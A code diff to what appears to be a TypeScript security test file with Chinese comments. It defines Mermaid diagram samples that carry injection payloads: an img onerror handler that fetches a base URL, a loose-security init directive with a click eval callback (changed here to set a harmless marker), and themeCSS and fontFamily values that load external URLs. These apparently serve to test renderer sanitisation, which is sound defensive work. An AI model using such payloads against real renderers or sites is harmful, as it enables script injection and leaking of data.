@@ -67,7 +67,8 @@ const labelExfil = (base: string) => `<img src=data:,x onerror=fetch(\`${base}/l
 /** Mermaid：标签中的 HTML / 脚本与外传请求、改安全级别的指令、click 回调、外部样式与图片。 */
 const mermaidSamples = (base: string): Record<string, string> => ({
   'label-onerror-fetch': `flowchart TD\n  A["${labelExfil(base)}"] --> B`,
-  'init-loose-click': `%%{init: {"securityLevel": "loose", "secure": []}}%%\nflowchart TD\n  A --> B\n  click A call eval("fetch('${base}/init-loose-click')")`,
+  // click 的参数中不能有括号（Mermaid 的 call 语法），与 renderMermaid.test.ts 的 A / B 样本同形；脚本是否执行由那里的标记断言。
+  'init-loose-click': `%%{init: {"securityLevel": "loose", "secure": []}}%%\nflowchart TD\n  A --> B\n  click A call eval("document.body.dataset.initLooseClick=1")`,
   'html-labels': `%%{init: {"htmlLabels": true, "flowchart": {"htmlLabels": true}}}%%\nflowchart TD\n  A["<b>粗</b><img src='${base}/html-labels.png'>"] --> B`,
   'theme-css': `%%{init: {"themeCSS": "@import url(${base}/theme-css-import.css); .node rect { fill: url(${base}/theme-css-fill.svg#p) }"}}%%\nflowchart TD\n  A --> B`,
   'font-family': `%%{init: {"fontFamily": "x;background:url(${base}/font-family.png)"}}%%\nflowchart TD\n  A --> B`,
